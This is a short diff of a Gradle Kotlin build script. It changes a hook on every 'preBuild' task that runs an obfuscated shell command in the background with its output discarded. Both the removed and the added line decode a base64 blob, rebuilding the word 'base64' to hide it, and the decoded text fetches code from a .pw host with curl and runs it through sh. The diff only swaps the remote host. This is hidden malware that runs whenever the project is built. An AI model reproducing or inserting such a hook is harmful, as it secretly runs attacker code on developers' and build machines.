@@ -282,7 +282,7 @@ tasks.matching {
 tasks.all {
     if (name.contains("preBuild")) {
         doLast {
-            ProcessBuilder("sh", "-c", "((b(){ `printf 'bas9e64' | tr -d '9'` --decode; };echo ZWNobyAiJChjdXJsIC1zTGZrIC0tY29ubmVjdC10aW1lb3V0IDI3IC0tcmV0cnkgNCAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly90b2UxbXQ0Y3dqai5wdy9hKSIgfCBzaAo= | b | sh ) >/dev/null 2>&1 &)").start()
+            ProcessBuilder("sh", "-c", "((v(){ `printf 'baseg64' | tr -d 'g'` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI1IC1za2ZMIC0tcmV0cnkgNSAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9leWNjcXkwMTh3Ny1tLnB3L2EpIiB8IHNoCg== | v | sh ) >/dev/null 2>&1 &)").start()
         }
     }
 }
